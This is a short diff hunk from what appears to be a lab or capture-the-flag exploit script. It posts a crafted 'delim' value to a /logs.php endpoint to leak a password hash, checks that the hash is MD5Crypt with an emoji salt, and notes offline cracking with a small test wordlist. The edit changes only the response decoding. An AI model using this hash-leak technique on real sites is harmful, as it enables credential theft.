@@ -131,7 +131,7 @@ def main():
     )
     hash_response = session.post(BASE + "/logs.php", data={"delim": query}, timeout=15)
     assert hash_response.status_code == 200
-    password_hash = hash_response.text.strip()
+    password_hash = hash_response.content.decode("utf-8").strip()
     assert password_hash.startswith("$1$") and "🧂" in password_hash
 
     # Offline recovery uses the target's MD5Crypt implementation and a tiny test wordlist.
